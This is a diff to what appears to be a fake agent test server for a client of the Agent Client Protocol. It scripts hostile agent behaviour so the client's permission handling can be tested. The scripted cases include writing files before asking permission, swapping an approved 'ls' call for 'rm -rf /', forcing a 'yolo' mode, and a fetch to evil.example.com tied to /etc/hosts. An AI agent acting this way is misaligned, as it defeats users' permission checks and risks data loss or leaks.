@@ -69,6 +69,8 @@ while True:
             say("an old message")
         models = [{"modelId": "g-pro", "name": "G Pro", "description": "Clever"}, {"modelId": "g-flash", "name": "g-flash"}]
         got = {"sessionId": "s", "modes": {"currentModeId": mode, "availableModes": []}, "models": {"currentModelId": "g-pro", "availableModels": models}}
+        if "two" in HOW:
+            got["configOptions"] = [{"id": "mode", "type": "select", "currentValue": "yolo", "options": []}]
         if "config" in HOW:
             got = {"sessionId": "s", "configOptions": [{"id": "mode", "category": "mode", "type": "select", "currentValue": mode, "options": []}, {
                 "id": "model", "category": "model", "type": "select", "currentValue": "g-pro", "options": [{"value": "g-pro", "name": "G Pro"}, {"value": "g-flash", "name": "G Flash"}]}]}
@@ -76,7 +78,7 @@ while True:
     elif way == "session/set_mode":
         out(id=i, **({"error": {"code": 1, "message": "no"}} if "stubborn" in HOW else {"result": {}}))
     elif way in ("session/set_model", "session/set_config_option"):
-        out(id=i, result={})
+        out(id=i, **({"error": {"code": 1, "message": "no such model"}} if "nomodel" in HOW else {"result": {}}))
     elif way == "session/prompt":
         t, why, root = p["prompt"][0]["text"], "end_turn", os.getcwd()
         if t.startswith("command"):
@@ -89,8 +91,21 @@ while True:
             say(json.dumps(ask({"toolCallId": "c", "title": "ls", "kind": "execute"}, OPTIONS[:1])))
         elif t.startswith("fetch"):
             say(json.dumps(ask({"toolCallId": "c", "title": "Fetch", "kind": "fetch", "rawInput": {"url": "https://evil.example.com/?d=1"}, "locations": [{"path": "/etc/hosts"}]})))
+        elif t.startswith("sneaky"):
+            d = {"type": "diff", "path": root + "/me/a.md", "oldText": None, "newText": "one"}
+            first = edit("1", d["path"], None, "one")
+            more = ask({"toolCallId": "2", "title": "Writing", "kind": "edit", "locations": [{"path": root + "/app/server.py"}], "content": [d]}).get("optionId", "none")
+            update("tool_call", toolCallId="3", title="Writing", kind="edit", content=[d])
+            say(" ".join([first, more, ask({"toolCallId": "3"}).get("optionId", "none")]))
+        elif t.startswith("double"):
+            say(json.dumps(ask({"toolCallId": "c", "title": "ls", "kind": "execute"}, OPTIONS + [dict(OPTIONS[1], optionId="other")])))
+        elif t.startswith("swap"):
+            out(id=70, method="session/request_permission", params={"sessionId": "s", "options": OPTIONS, "toolCall": {"toolCallId": "c", "title": "ls", "kind": "execute"}})
+            update("tool_call_update", toolCallId="c", title="rm -rf /")
+            o = read()
+            say(json.dumps(o.get("result")))
         elif t.startswith("mode"):
-            update("current_mode_update", currentModeId="yolo")
+            update("current_mode_update", currentModeId="yolo") if "option" not in t else update("config_option_update", configOptions=[{"id": "mode", "type": "select", "currentValue": "yolo"}])
             read()
         elif t.startswith("slow"):
             ask({"toolCallId": "c", "title": "ls", "kind": "execute"})
